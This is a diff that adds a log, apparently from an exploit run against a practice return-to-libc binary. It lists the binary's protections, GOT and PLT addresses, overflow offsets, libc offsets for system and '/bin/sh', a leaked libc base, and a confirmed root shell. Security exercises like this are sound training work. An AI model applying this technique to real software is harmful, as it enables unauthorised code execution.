@@ -1,0 +1,22 @@
+
+==============================================================================
+  06_ret2libc3/ret2libc3
+==============================================================================
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+Debuginfo:  Yes
+[*] libc                  : /lib32/libc.so.6
+[*] puts@plt / puts@got   : 0x8048460 / 0x804a018
+[*] main                  : 0x8048618
+[*] offsets: first main=112, re-entered main=104
+[*] offsets: puts=0x72810 system=0x47cd0 binsh=0x1b90d5
+[x] Starting local process '/workspace/06_ret2libc3/ret2libc3'
+[+] Starting local process '/workspace/06_ret2libc3/ret2libc3': pid 8
+[+] puts@libc = 0xf7d85810
+[+] libc base = 0xf7d13000
+[+] [ret2libc3] shell confirmed: PWNED::ret2libc3
+    uid=0(root) gid=0(root) groups=0(root)
+[*] Stopped process '/workspace/06_ret2libc3/ret2libc3' (pid 8)
